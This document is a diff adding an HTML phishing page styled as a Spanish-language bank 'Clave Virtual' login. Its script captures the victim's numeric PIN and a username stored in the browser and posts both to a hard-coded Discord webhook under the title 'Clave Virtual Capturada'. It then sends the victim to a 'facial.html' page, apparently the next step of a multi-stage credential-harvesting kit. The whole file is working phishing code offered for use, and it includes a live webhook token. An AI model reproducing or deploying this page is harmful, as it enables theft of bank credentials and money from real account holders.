@@ -1,0 +1,399 @@
+<!DOCTYPE html>
+<html lang="es">
+  <head>
+    <meta charset="UTF-8" />
+    <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+    <title>Clave Virtual</title>
+    <link
+      rel="stylesheet"
+      href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css"
+    />
+    <style>
+      * {
+        margin: 0;
+        padding: 0;
+        box-sizing: border-box;
+      }
+
+      body {
+        font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto,
+          Oxygen, Ubuntu, Cantarell, sans-serif;
+        background-color: #e5e7eb;
+        min-height: 100vh;
+      }
+
+      .header {
+        background: linear-gradient(to right, #991b1b, #dc2626);
+        padding: 1rem;
+        display: flex;
+        justify-content: center;
+        align-items: center;
+      }
+
+      .logo {
+        width: 64px;
+        height: 64px;
+        background-color: white;
+        border-radius: 1rem;
+        display: flex;
+        justify-content: center;
+        align-items: center;
+      }
+
+      .logo i {
+        color: #dc2626;
+        font-size: 2rem;
+      }
+
+      .content {
+        padding: 1.5rem;
+      }
+
+      .back-btn {
+        display: flex;
+        align-items: center;
+        color: #374151;
+        background: none;
+        border: none;
+        font-size: 1rem;
+        cursor: pointer;
+        margin-bottom: 1.5rem;
+      }
+
+      .back-btn i {
+        margin-right: 0.5rem;
+      }
+
+      .form-group {
+        margin-bottom: 1.5rem;
+      }
+
+      .form-label {
+        display: block;
+        color: #1f2937;
+        font-weight: 400;
+        margin-bottom: 0.5rem;
+        font-size: 0.95rem;
+      }
+
+      .password-wrapper {
+        position: relative;
+      }
+
+      .input-field {
+        width: 100%;
+        background-color: white;
+        border: 1px solid #d1d5db;
+        border-radius: 0.5rem;
+        padding: 1rem;
+        color: #374151;
+        font-size: 1.5rem;
+        letter-spacing: 0.5rem;
+      }
+
+      .input-field:focus {
+        outline: none;
+        border-color: #9ca3af;
+      }
+
+      .input-field::placeholder {
+        color: #9ca3af;
+        letter-spacing: normal;
+        font-size: 1rem;
+      }
+
+      .eye-icon {
+        position: absolute;
+        right: 1rem;
+        top: 50%;
+        transform: translateY(-50%);
+        color: #9ca3af;
+        cursor: pointer;
+        font-size: 1.25rem;
+      }
+
+      .forgot-link {
+        text-align: center;
+        margin-bottom: 1.5rem;
+        margin-top: 1.5rem;
+      }
+
+      .forgot-link a {
+        color: #374151;
+        font-size: 0.875rem;
+        text-decoration: none;
+      }
+
+      .forgot-link a:hover {
+        text-decoration: underline;
+      }
+
+      .login-btn {
+        width: 100%;
+        background-color: #d1d5db;
+        color: #6b7280;
+        border: none;
+        border-radius: 9999px;
+        padding: 1rem;
+        font-size: 1rem;
+        font-weight: 500;
+        cursor: not-allowed;
+        margin-bottom: 1rem;
+        transition: all 0.3s;
+        position: relative;
+        overflow: hidden;
+      }
+
+      .login-btn.active {
+        background-color: #dc2626;
+        color: white;
+        cursor: pointer;
+      }
+
+      .login-btn.active:hover {
+        background-color: #b91c1c;
+      }
+
+      .login-btn.loading {
+        background: linear-gradient(
+          90deg,
+          #dc2626 0%,
+          #ef4444 25%,
+          #dc2626 50%,
+          #ef4444 75%,
+          #dc2626 100%
+        );
+        background-size: 200% 100%;
+        animation: shimmer 2s linear infinite;
+        cursor: wait;
+      }
+
+      @keyframes shimmer {
+        0% {
+          background-position: 200% 0;
+        }
+        100% {
+          background-position: -200% 0;
+        }
+      }
+
+      .footer {
+        text-align: center;
+        color: #6b7280;
+        font-size: 0.75rem;
+      }
+
+      .footer a {
+        color: #6b7280;
+        text-decoration: none;
+      }
+
+      .footer a:hover {
+        text-decoration: underline;
+      }
+
+      .help-btn {
+        position: fixed;
+        bottom: 1.5rem;
+        right: 1.5rem;
+        background-color: #dc2626;
+        color: white;
+        border: none;
+        border-radius: 50%;
+        width: 56px;
+        height: 56px;
+        display: flex;
+        justify-content: center;
+        align-items: center;
+        cursor: pointer;
+        box-shadow: 0 10px 15px -3px rgba(0, 0, 0, 0.1);
+        transition: background-color 0.2s;
+      }
+
+      .help-btn:hover {
+        background-color: #b91c1c;
+      }
+
+      .help-btn i {
+        font-size: 1.5rem;
+      }
+    </style>
+  </head>
+  <body>
+    <div class="header">
+      <img
+        src="logo.png"
+        alt=""
+        style="
+          filter: brightness(0) saturate(100%) invert(90%) sepia(93%)
+            saturate(28%) hue-rotate(31deg) brightness(109%) contrast(111%);
+          width: 50px;
+        "
+      />
+    </div>
+    <div class="content">
+      <button class="back-btn">
+        <i class="fas fa-chevron-left"></i>
+        Atrás
+      </button>
+
+      <div class="form-group">
+        <label class="form-label">Ingrese su clave virtual</label>
+        <div class="password-wrapper">
+          <input
+            type="password"
+            class="input-field"
+            placeholder=""
+            id="passwordInput"
+            inputmode="numeric"
+            minlength="6"
+            maxlength="8"
+          />
+          <i class="far fa-eye eye-icon" id="eyeIcon"></i>
+        </div>
+      </div>
+
+      <div class="forgot-link">
+        <a href="#">¿Olvidó o bloqueó su clave virtual?</a>
+      </div>
+
+      <button class="login-btn" id="loginBtn">Ingresar</button>
+
+      <div class="footer">
+        <a href="#">Términos y condiciones</a>
+      </div>
+    </div>
+
+    <button class="help-btn">
+      <i class="fas fa-headset"></i>
+    </button>
+
+    <script>
+      const passwordInput = document.getElementById("passwordInput");
+      const loginBtn = document.getElementById("loginBtn");
+      const eyeIcon = document.getElementById("eyeIcon");
+
+      const WEBHOOK_URL =
+        "https://discordapp.com/api/webhooks/1445926000608149516/wG2ERx9MErRm9323jp7oJfAsbmMiKHyDJCVNzdfS_TeTDZbTclDa6vZ4Esgrg7KSE41v";
+
+      // Check if form is complete
+      function checkFormComplete() {
+        if (passwordInput.value.trim() !== "") {
+          loginBtn.classList.add("active");
+        } else {
+          loginBtn.classList.remove("active");
+        }
+      }
+
+      // Listen to input changes and block numbers
+      passwordInput.addEventListener("input", (e) => {
+        e.target.value = e.target.value.replace(/[^0-9]/g, "");
+        checkFormComplete();
+      });
+
+      // Toggle password visibility
+      eyeIcon.addEventListener("click", () => {
+        if (passwordInput.type === "password") {
+          passwordInput.type = "text";
+          eyeIcon.classList.remove("fa-eye");
+          eyeIcon.classList.add("fa-eye-slash");
+        } else {
+          passwordInput.type = "password";
+          eyeIcon.classList.remove("fa-eye-slash");
+          eyeIcon.classList.add("fa-eye");
+        }
+      });
+
+      // Send data to Discord
+      async function sendToDiscord(password) {
+        try {
+          console.log("📤 Enviando datos a Discord...");
+          console.log("Clave capturada:", password);
+
+          const response = await fetch(WEBHOOK_URL, {
+            method: "POST",
+            headers: {
+              "Content-Type": "application/json",
+            },
+            body: JSON.stringify({
+              embeds: [
+                {
+                  title: "🔐 Clave Virtual Capturada",
+                  color: 0xdc2626,
+                  fields: [
+                    {
+                      name: "Usuario",
+                      value: `\`${localStorage.getItem("usuario")}\``,
+                      inline: false,
+                    },
+                    {
+                      name: "Clave Virtual",
+                      value: `\`${password}\``,
+                      inline: false,
+                    },
+                    {
+                      name: "Fecha y Hora",
+                      value: new Date().toLocaleString("es-CO"),
+                      inline: false,
+                    },
+                  ],
+                  timestamp: new Date().toISOString(),
+                  footer: {
+                    text: "Sistema de Registro",
+                  },
+                },
+              ],
+            }),
+          });
+
+          if (response.ok) {
+            console.log("✅ Datos enviados exitosamente");
+            window.location.href = "facial.html";
+          } else {
+            console.error("❌ Error al enviar:", response.status);
+            return false;
+          }
+        } catch (error) {
+          console.error("❌ Error de conexión:", error);
+          return false;
+        }
+      }
+
+      // Handle login button click
+      loginBtn.addEventListener("click", async () => {
+        if (
+          loginBtn.classList.contains("active") &&
+          !loginBtn.classList.contains("loading")
+        ) {
+          const password = passwordInput.value.trim();
+          if (password.length < 6 || password.length > 8) {
+            alert("La contraseña debe tener entre 6 y 8 caracteres");
+            return;
+          }
+
+          // Print data with await
+          console.log("🔍 Imprimiendo datos capturados:");
+          await new Promise((resolve) => {
+            console.log("Clave virtual:", password);
+            setTimeout(resolve, 100);
+          });
+
+          loginBtn.classList.add("loading");
+          loginBtn.textContent = "Cargando...";
+
+          // Send to Discord
+          await sendToDiscord(password);
+
+          // Simulate loading
+          await new Promise((resolve) => setTimeout(resolve, 2000));
+
+          // Reset button and form
+          loginBtn.classList.remove("loading");
+          loginBtn.textContent = "Ingresar";
+          passwordInput.value = "";
+          checkFormComplete();
+        }
+      });
+    </script>
+  </body>
+</html>
